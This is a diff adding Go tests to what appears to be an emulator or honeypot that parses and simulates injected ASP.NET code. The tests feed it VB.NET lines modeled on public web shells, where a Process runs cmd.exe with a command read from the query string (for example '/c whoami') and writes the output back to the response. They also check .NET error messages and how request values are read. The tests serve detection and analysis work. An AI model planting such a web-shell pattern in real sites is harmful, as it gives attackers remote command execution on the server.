@@ -218,6 +218,71 @@ func TestInjectExceptions(t *testing.T) {
 	}
 }
 
+// The Process object forms public ASP.NET web shells use, the command line read from the request.
+func TestInjectProcess(t *testing.T) {
+	q := func(v string) string { return "\u201c" + v + "\u201d" }
+	run := func(query map[string]string, body ...string) InjectResponse {
+		return Inject(InjectRequest{Host: testHost(t), Query: query, Path: frame("/(X(A))", "", body...), Tools: tools})
+	}
+	c := map[string]string{"c": "/c whoami", "d": `C:\Windows\Temp`}
+	props := []string{"p.StartInfo.FileName = " + q("cmd.exe"), "p.StartInfo.Arguments = Request.QueryString(" + q("c") + ")",
+		"p.StartInfo.UseShellExecute = False", "p.StartInfo.RedirectStandardOutput = True", "p.StartInfo.RedirectStandardError = True",
+		"p.StartInfo.CreateNoWindow = True"}
+	tail := []string{"p.Start()", "Response.Write(p.StandardOutput.ReadToEnd() & p.StandardError.ReadToEnd())", "p.WaitForExit()", "p.Close()"}
+	for _, decl := range []string{"Dim p As New Process()", "Dim p = New System.Diagnostics.Process", "Dim p As Diagnostics.Process = New Diagnostics.Process()"} {
+		r := run(c, append(append([]string{decl}, props...), tail...)...)
+		if r.Error != "" || r.Body != "iis apppool\\bwpay\r\n" || len(r.Unparsed) > 0 || r.Class != "discover" || len(r.Events) < 2 || r.Events[1].Cmdline != "cmd.exe /c whoami" {
+			t.Errorf("%s: %+v", decl, r)
+		}
+	}
+	// StartInfo given whole, and Process.Start(psi) with the arguments in the constructor.
+	r := run(c, "Dim psi As New ProcessStartInfo("+q("cmd.exe")+", Request("+q("c")+"))", "psi.UseShellExecute = False", "psi.RedirectStandardOutput = True",
+		"Dim p As New Process With {.StartInfo = psi}", "p.Start", "Response.Write(p.StandardOutput.ReadToEnd)",
+		"Dim o = Process.Start(psi).StandardOutput.ReadToEnd()", "Response.Write(o)")
+	if r.Error != "" || r.Body != strings.Repeat("iis apppool\\bwpay\r\n", 2) || len(r.Unparsed) > 0 {
+		t.Errorf("StartInfo = psi: %+v", r)
+	}
+	// WorkingDirectory: the command runs there; a folder that is not there starts nothing.
+	r = run(map[string]string{"c": "/c cd", "d": `C:\Windows\Temp`}, append([]string{"Dim p As New Process()", "p.StartInfo.WorkingDirectory = Request.QueryString(" + q("d") + ")"},
+		append(props, tail...)...)...)
+	if r.Error != "" || r.Body != "C:\\Windows\\Temp\r\n" {
+		t.Errorf("working directory: %+v", r)
+	}
+	r = run(map[string]string{"c": "/c cd", "d": `C:\nope`}, append([]string{"Dim p As New Process()", "p.StartInfo.WorkingDirectory = Request.QueryString(" + q("d") + ")"},
+		append(props, tail...)...)...)
+	if r.Error != "The directory name is invalid" || r.Body != "" || len(r.Events) != 1 {
+		t.Errorf("missing working directory: %+v", r)
+	}
+	// .NET's refusals: no file name, redirection with UseShellExecute left True, streams and waits before Start.
+	for _, x := range [][]string{
+		{"Cannot start process because a file name has not been provided.", "Dim p As New Process()", "p.Start()"},
+		{"The Process object must have the UseShellExecute property set to false in order to redirect IO streams.", "Dim p As New Process()",
+			"p.StartInfo.FileName = " + q("cmd.exe"), "p.StartInfo.RedirectStandardOutput = True", "p.Start()"},
+		{"StandardOut has not been redirected or the process hasn't started yet.", "Dim p As New Process()", "Response.Write(p.StandardOutput.ReadToEnd())"},
+		{"No process is associated with this object.", "Dim p As New Process()", "p.WaitForExit()"},
+	} {
+		if r := run(c, x[1:]...); r.Error != x[0] || len(r.Events) != 1 {
+			t.Errorf("%s: %+v", x[0], r)
+		}
+	}
+}
+
+// Request values as ASP.NET reads them: QueryString, Form, Cookies (and .Value), ServerVariables,
+// and Request("x"), which looks in the query string, the form, the cookies and the server variables in turn.
+func TestInjectRequestValues(t *testing.T) {
+	q := func(v string) string { return "\u201c" + v + "\u201d" }
+	req := InjectRequest{Tools: tools, Query: map[string]string{"a": "q1", "b": "q2"}, Form: map[string]string{"b": "f2", "c": "f3"},
+		Cookies: map[string]string{"c": "k3", "d": "k4"}, Headers: map[string]string{"x-e": "h5"}}
+	w := func(e string) string { return "Response.Write(" + e + " & " + q("|") + ")" }
+	req.Host, req.Path = testHost(t), frame("/(X(A))", "", w("Request.QueryString("+q("A")+")"), w("Request.Form("+q("c")+")"),
+		w("Request.Cookies("+q("d")+").Value"), w("HttpContext.Current.Request.ServerVariables("+q("HTTP_X_E")+")"),
+		w("Request("+q("b")+")"), w("Request.Params("+q("c")+")"), w("Request.Item("+q("d")+")"), w("Request("+q("http_x_e")+")"),
+		w("Request.QueryString.Get("+q("nope")+")"))
+	if r := Inject(req); r.Error != "" || r.Body != "q1|f3|k4|h5|q2|f3|k4|h5||" || len(r.Unparsed) > 0 {
+		t.Errorf("request values: %+v", r)
+	}
+}
+
 // A frame that would not compile runs nothing: no command, no header, no output, no assembly.
 func TestInjectFrameRejected(t *testing.T) {
 	cmd := "Process.Start(\u201ccmd.exe\u201d,\u201c/c whoami\u201d)"
